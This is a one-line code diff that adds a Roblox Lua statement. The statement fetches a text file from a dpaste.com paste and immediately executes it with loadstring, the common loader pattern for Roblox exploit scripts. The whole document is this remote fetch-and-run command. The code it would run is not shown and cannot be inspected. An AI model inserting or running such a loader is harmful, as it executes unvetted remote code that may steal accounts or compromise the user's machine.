@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://dpaste.com/9MGVBAR3A.txt", true))()
